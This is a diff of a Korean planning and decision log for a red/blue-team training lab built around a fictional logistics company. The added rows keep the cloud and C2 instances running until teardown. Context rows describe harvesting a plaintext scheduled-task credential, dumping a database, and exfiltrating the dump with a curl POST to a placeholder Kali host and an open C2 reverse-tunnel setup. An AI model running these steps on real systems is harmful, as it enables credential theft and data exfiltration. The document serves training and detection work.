@@ -64,6 +64,8 @@ flowchart LR
 | D-39 | 5단계 DB 덤프 경로 | DC `svc_backup` 예약작업(`SkyLogis_DB_Backup`)에 MySQL 백업 계정(`backup_admin`) 평문 credential 보관. DA 권한으로 `schtasks /query /tn "SkyLogis_DB_Backup" /xml` → 평문 발견 → `SKY-DB01:3306` 직접 접속 → `SELECT * FROM shipment_recipients` 덤프. `backup_admin`은 `skylogis_db` 전체 `ALL PRIVILEGES`(과도 권한). `ufw`에 `10.20.30.10 → 3306` 허용(백업 업무 정당화). 5단계 재발방지: 평문 제거(자격 증명 관리자), `backup_admin` 최소 권한, 3306 출발지 한정 | ② `SKY-API01` `api.env`의 `customer_api` 탈취(1단계 `application.properties`와 패턴 중복), ③ `SKY-DB01` OS 직접 접근(경로 단순, 증거·교훈 적음) | 사용자 확정(2026-12-05). 예약작업 평문 credential은 실무에서 흔한 취약점이며 ISMS-P 2.5.4(접근권한 관리)·2.9.1(접근통제) 갭을 명확히 시연 |
 | D-40 | 5단계 유출 채널 | `SKY-DC01`에서 `curl`로 Kali 수신 서버(`python3 -m http.server` 또는 `nc -l`)에 HTTPS/HTTP 전송. 덤프 ZIP을 `curl -X POST -F "file=@dump.zip" http://<Kali_IP>:<PORT>/upload`로 전송. `SKY-FW01` 기본 정책이 서버망→WAN 아웃바운드를 허용하는 "설정 미흡" 기준선(5단계 재발방지에서 차단). Suricata `ET POLICY` 대용량 외부 전송 탐지, filterlog 세션 기록 | ② DNS 터널링(구현 복잡도 높고 추가 도구 필요, 교육 초점 분산), ③ `nc` 평문(현실성 낮음) | 사용자 확정(2026-12-05). HTTP 기반 유출은 실무에서 가장 흔한 패턴이며 Suricata 룰로 대용량 외부 전송 탐지를 자연스럽게 시연 |
 | D-41 | AI 파트 코드 레포 | 개인 레포 `skylogis-ai`, 코드 경로 `ai/` (D-37 방식) | 레포 없이 장비에서만 작업 | 사용자 확정(2026-12-07) |
+| D-42 | 클라우드 운영 방식 | 12/07 apply 이후 12/28 해체까지 웹·GW·ALB **상시 가동**. 중지·destroy 없이 변경은 CI `apply`로만 반영(웹·GW는 `ignore_changes = [ami, user_data]`라 교체 없음, GW는 WG 키 변경 시에만 교체). Route 53 호스팅 존은 bootstrap 소유로 상시 유지. C2 EC2는 D-43 | 실습 외 시간 EC2 Stop(야간·주말 중지 4주 약 `$48.5`), 매일 전체 destroy(12/04 — 재생성 때 호스팅 존 NS 변경·포털 재배포·WG/Wazuh 재설정 필요), ALB만 끄는 토글(평일 9~21시 약 `$19`) | 사용자 확정(2026-12-07). 21일 상시 가동 약 `$42~49`로 크레딧 `$150` 안에서 충분하고, 재기동·재설정 부담과 증거 연속성 단절을 없앰 |
+| D-43 | C2 EC2 운영 방식 | `skylogis-c2-ec2`도 12/28 해체까지 **상시 가동**(`TFVARS` `enable_c2 = true`). 공격이 없을 때는 Kali SSH 리버스 터널만 끊는다(1389·8888·4444는 터널이 붙어 있을 때만 응답). 노출: SSH 22는 Kali `/32`만·키 인증만, 콜백 포트는 `skylogis-web-sg`에서만, IAM 역할 없음. 해체 때 `enable_c2 = false`로 일괄 삭제. D-32의 경로·SG 설계는 그대로 | D-32의 공격일에만 `enable_c2 = true`, 실습 종료 후 즉시 terminate(공격일마다 `TFVARS` 통째 갱신·새 EIP를 Kali에 재설정) | 사용자 확정(2026-12-07). 21일 추가 비용 약 `$9`로 작고, 공격 준비 절차와 C2 IP 변경을 없앰 |
 
 ## 2. 미정 사항 (O-xx) — 담당자 확정 필요
 
@@ -128,3 +130,5 @@ stateDiagram-v2
 | 2026-12-05 | D-39 DB 덤프 경로 확정(O-02 종결): DC `svc_backup` 예약작업 평문 `backup_admin` → `SKY-DB01:3306` 직접 덤프 | R-DOC |
 | 2026-12-05 | D-40 유출 채널 확정(O-07 종결): `SKY-DC01`에서 `curl` HTTP 전송 → Kali 수신 서버 | R-DOC |
 | 2026-12-07 | D-41 AI 코드 레포 확정: 개인 레포 `skylogis-ai`, 코드 경로 `ai/` | R-DOC |
+| 2026-12-07 | D-42 클라우드 상시 가동 확정: 12/28까지 중지·destroy 없이 apply로만 변경 | R-AWS |
+| 2026-12-07 | D-43 C2 EC2 상시 가동 확정: D-32의 공격일 기동·즉시 terminate 대체 | R-AWS |
